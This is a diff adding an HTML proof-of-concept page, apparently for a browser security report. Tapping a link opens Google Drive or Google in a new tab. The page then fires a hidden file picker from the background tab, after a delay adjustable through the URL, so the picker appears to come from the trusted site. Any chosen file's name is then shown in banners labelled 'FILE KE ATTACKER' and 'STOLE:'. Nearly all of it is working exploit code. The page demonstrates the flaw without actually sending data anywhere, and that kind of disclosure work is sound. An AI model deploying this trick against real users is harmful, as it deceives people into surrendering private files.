@@ -1,0 +1,50 @@
+<!doctype html>
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>link</title>
+<style>
+  body{font:16px/1.4 system-ui,sans-serif;padding:12px}
+  a{display:block;padding:18px;background:#e8f0fe;font-size:19px;margin:10px 0}
+  #log{font:12px/1.3 monospace;background:#eee;padding:8px;white-space:pre-wrap}
+  #banner{display:none;position:fixed;left:0;top:0;right:0;padding:14px;background:#b00;color:#fff;font:16px system-ui;text-align:center}
+</style>
+
+<div id="banner"></div>
+<input type="file" id="f" hidden>
+
+<a href="https://drive.google.com/drive/" target="_blank" onclick="arm(event)">https://drive.google.com/drive/ &mdash; tap this link</a>
+<a href="https://www.google.com" target="_blank" onclick="arm(event)">https://www.google.com &mdash; tap this link</a>
+
+<div id="log">log:\n(?d=0|500|1500 untuk ubah delay)</div>
+
+<script>
+const q = new URLSearchParams(location.search);
+const delay = +q.get('d') || 0;
+const log = document.getElementById('log');
+const f = document.getElementById('f');
+const banner = document.getElementById('banner');
+const note = m => log.textContent += '\n' + m;
+
+// The link itself opens the trusted site in a new foreground tab; the picker is
+// fired from this tab once it is already in the background.
+function arm(e) {
+  note('link clicked, delay=' + delay + ' ms');
+  if (!delay) {
+    fire();
+  } else {
+    setTimeout(fire, delay);
+  }
+}
+
+function fire() {
+  note('fire (' + new Date().toLocaleTimeString() + ')');
+  f.click();
+}
+
+f.addEventListener('change', () => {
+  const file = f.files[0];
+  banner.textContent = 'FILE KE ATTACKER: ' + (file ? file.name + ' (' + file.size + ' B)' : 'none');
+  banner.style.display = 'block';
+  document.title = 'STOLE: ' + (file ? file.name : '?');
+  note('change: ' + (file ? file.name : 'none'));
+});
+</script>
